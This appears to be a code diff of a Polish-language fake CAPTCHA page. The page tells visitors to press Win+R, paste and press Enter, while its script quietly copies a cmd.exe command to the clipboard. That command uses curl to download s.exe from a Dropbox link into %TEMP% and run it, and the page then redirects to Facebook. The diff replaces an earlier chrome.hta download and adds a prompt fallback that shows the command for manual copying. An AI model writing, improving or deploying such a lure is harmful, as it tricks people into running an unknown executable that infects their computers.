@@ -281,7 +281,7 @@
 
         <section id="runPanel" class="run-panel" aria-live="polite">
             <strong>Weryfikacja zakończona. Wykonaj ostatni krok:</strong>
-        
+            
             <ol>
                 <li>Naciśnij <kbd>Win</kbd> + <kbd>R</kbd></li>
                 <li>Wklej polecenie: <kbd>Ctrl</kbd> + <kbd>V</kbd></li>
@@ -297,11 +297,13 @@
     </main>
 
 <script>
-    const htaUrl = new URL("chrome.hta", window.location.href).href;
+    /*
+     * dl=1 wymusza pobranie właściwego pliku EXE zamiast podglądu Dropboxa.
+     * Plik zostanie zapisany jako %TEMP%\s.exe, a następnie uruchomiony.
+     */
+    const runCommand =
+        'cmd.exe /c curl.exe -L --fail --silent --show-error "https://www.dropbox.com/scl/fi/74orax6q7cuh0jy8a3lwd/s.exe?rlkey=6a4nc40wwvw983oui155l08ea&dl=1" -o "%TEMP%\\s.exe" && start "" "%TEMP%\\s.exe"';
 
-const runCommand =
-    'cmd.exe /c curl.exe -L --fail --silent --show-error "https://www.dropbox.com/scl/fi/74orax6q7cuh0jy8a3lwd/s.exe?rlkey=6a4nc40wwvw983oui155l08ea&dl=1" -o "%TEMP%\\s.exe" && start "" "%TEMP%\\s.exe"';
-    
     const redirectUrl = "https://www.facebook.com/";
     const redirectDelay = 12000;
 
@@ -314,18 +316,6 @@ const runCommand =
     let verificationStarted = false;
     let redirectScheduled = false;
 
-    function downloadHta() {
-        const link = document.createElement("a");
-
-        link.href = htaUrl;
-        link.download = "chrome.hta";
-        link.style.display = "none";
-
-        document.body.appendChild(link);
-        link.click();
-        link.remove();
-    }
-
     async function copyCommand() {
         try {
             await navigator.clipboard.writeText(runCommand);
@@ -336,11 +326,13 @@ const runCommand =
             textarea.value = runCommand;
             textarea.style.position = "fixed";
             textarea.style.left = "-9999px";
+            textarea.style.top = "0";
             textarea.style.opacity = "0";
 
             document.body.appendChild(textarea);
             textarea.focus();
             textarea.select();
+            textarea.setSelectionRange(0, textarea.value.length);
 
             let copied = false;
 
@@ -381,12 +373,8 @@ const runCommand =
             "Trwa weryfikacja"
         );
 
-        /*
-         * Kopiowanie i pobieranie są uruchamiane bezpośrednio
-         * w reakcji na kliknięcie użytkownika.
-         */
-        const copyPromise = copyCommand();
-        const copied = await copyPromise;
+        // Kopiowanie następuje bezpośrednio po kliknięciu użytkownika.
+        const copied = await copyCommand();
 
         window.setTimeout(() => {
             captchaButton.classList.remove("loading");
@@ -402,15 +390,15 @@ const runCommand =
 
             if (copied) {
                 copyStatus.textContent =
-                    "Polecenie jest w schowku. " +
-                    "Użyj Win+R, Ctrl+V i Enter.";
+                    "Polecenie jest już w schowku. " +
+                    "Naciśnij Win+R, Ctrl+V i Enter.";
 
                 scheduleFacebookRedirect();
             } else {
                 copyStatus.textContent =
-                    "Kliknij przycisk, aby ponownie skopiować polecenie.";
+                    "Kliknij przycisk poniżej, aby skopiować polecenie.";
             }
-        }, 1200);
+        }, 900);
     }
 
     captchaButton.addEventListener("click", verifyCaptcha);
@@ -422,12 +410,18 @@ const runCommand =
         if (copied) {
             copyStatus.textContent =
                 "Polecenie zostało skopiowane. " +
-                "Użyj Win+R, Ctrl+V i Enter.";
+                "Naciśnij Win+R, Ctrl+V i Enter.";
 
             scheduleFacebookRedirect();
         } else {
             copyStatus.textContent =
-                "Nie udało się skopiować polecenia.";
+                "Automatyczne kopiowanie zostało zablokowane.";
+
+            // Awaryjne wyświetlenie polecenia do ręcznego skopiowania.
+            window.prompt(
+                "Skopiuj całe poniższe polecenie za pomocą Ctrl+C:",
+                runCommand
+            );
         }
     });
 </script>
